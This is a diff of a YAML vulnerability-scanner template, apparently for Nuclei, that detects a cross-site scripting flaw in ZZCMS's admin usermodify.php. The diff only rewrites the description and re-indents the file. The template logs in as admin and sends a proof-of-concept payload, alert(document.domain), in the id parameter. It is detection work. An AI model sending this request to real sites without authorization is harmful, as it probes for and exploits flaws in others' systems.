@@ -4,9 +4,9 @@ info:
   name: ZZCMS - Cross-Site Scripting
   author: ritikchaddha
   severity: high
-  description: ZZCMS contains a cross-site scripting vulnerability. An attacker can execute arbitrary script and thus steal cookie-based authentication credentials and launch other attacks.
+  description: ZZCMS has a Cross-Site Scripting (XSS) vulnerability. This allows an attacker to run harmful code in a user's browser, potentially stealing login credentials or performing unauthorized actions. The IT team should update ZZCMS to a secure version.
   reference:
-    - https://github.com/JcQSteven/blog/issues/20
+  - https://github.com/JcQSteven/blog/issues/20
   classification:
     cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N
     cvss-score: 7.2
@@ -17,22 +17,22 @@ info:
   tags: zzcms,xss,authenticated,vuln
 
 http:
-  - raw:
-      - |
-        POST /admin/logincheck.php HTTP/1.1
-        Host: {{Hostname}}
-        Content-Type: application/x-www-form-urlencoded
+- raw:
+  - |
+    POST /admin/logincheck.php HTTP/1.1
+    Host: {{Hostname}}
+    Content-Type: application/x-www-form-urlencoded
 
-        admin={{username}}&pass={{password}}
-      - |
-        GET /admin/usermodify.php?id=1%22%2balert(document.domain)%2b%22 HTTP/1.1
-        Host: {{Hostname}}
+    admin={{username}}&pass={{password}}
+  - |
+    GET /admin/usermodify.php?id=1%22%2balert(document.domain)%2b%22 HTTP/1.1
+    Host: {{Hostname}}
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "contains(header_2, 'text/html')"
-          - "status_code_2 == 200"
-          - 'contains(body_2, "参数 1\"+alert(document.domain)+")'
-        condition: and
+  matchers:
+  - type: dsl
+    dsl:
+    - "contains(header_2, 'text/html')"
+    - "status_code_2 == 200"
+    - 'contains(body_2, "参数 1\"+alert(document.domain)+")'
+    condition: and
 # digest: 4a0a00473045022046fd8bcb756a4a7c4ff482de89563f37ef7dcacbaf1c02bfc9d738de95e8484a0221009206db34650a5362e566049ca80200444f1f25e9b654aa472cdb2b08256e6fee:922c64590222798bb761d5b6d8e72950
